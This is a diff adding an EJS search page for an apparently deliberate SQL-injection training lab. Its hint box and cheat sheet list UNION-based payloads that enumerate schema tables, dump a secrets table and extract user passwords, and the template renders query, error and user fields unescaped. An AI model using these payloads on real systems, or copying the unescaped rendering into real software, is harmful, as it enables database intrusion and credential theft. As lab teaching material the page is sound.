@@ -1,0 +1,68 @@
+<%- include('layout', { body: `
+  <h1 style="margin-bottom: 20px;">Search Users</h1>
+
+  <div class="card">
+    <form method="GET" action="/search">
+      <div style="display: flex; gap: 10px;">
+        <input type="text" name="q" placeholder="Search by username or email..."
+               value="${typeof query !== 'undefined' ? query : ''}" style="flex: 1;">
+        <button type="submit" class="btn">Search</button>
+      </div>
+    </form>
+  </div>
+
+  ${typeof error !== 'undefined' && error ? `
+    <div class="alert alert-error">
+      <strong>Error:</strong> ${error}
+    </div>
+  ` : ''}
+
+  <div class="hint" style="margin-top: 20px;">
+    <strong>Hint:</strong> This search is vulnerable to UNION-based SQL injection!<br>
+    <code>Try: ' UNION SELECT 1,2,3,4 --</code><br>
+    <code>Or: ' UNION SELECT table_name,column_name,data_type,null FROM information_schema.columns --</code>
+  </div>
+
+  ${typeof users !== 'undefined' && users.length > 0 ? `
+    <div class="card" style="margin-top: 30px;">
+      <h3 style="margin-bottom: 15px;">Results (${users.length} found)</h3>
+      <table>
+        <thead>
+          <tr>
+            <th>ID</th>
+            <th>Username</th>
+            <th>Email</th>
+            <th>Role</th>
+          </tr>
+        </thead>
+        <tbody>
+          ${users.map(u => `
+            <tr>
+              <td>${u.id}</td>
+              <td>${u.username}</td>
+              <td>${u.email}</td>
+              <td>${u.role}</td>
+            </tr>
+          `).join('')}
+        </tbody>
+      </table>
+    </div>
+  ` : (typeof query !== 'undefined' && query ? '<p style="margin-top: 20px; color: #aaa;">No results found.</p>' : '')}
+
+  <div class="card" style="margin-top: 30px;">
+    <h3 style="color: #00d4ff; margin-bottom: 15px;">SQL Injection Cheatsheet</h3>
+    <pre style="font-size: 0.85em;">
+-- Enumerate tables
+' UNION SELECT table_name,null,null,null FROM information_schema.tables WHERE table_schema='public' --
+
+-- Enumerate columns
+' UNION SELECT column_name,data_type,table_name,null FROM information_schema.columns WHERE table_name='secrets' --
+
+-- Extract data
+' UNION SELECT id::text,name,value,null FROM secrets --
+
+-- Get passwords
+' UNION SELECT username,password,email,role FROM users --
+    </pre>
+  </div>
+` }) %>
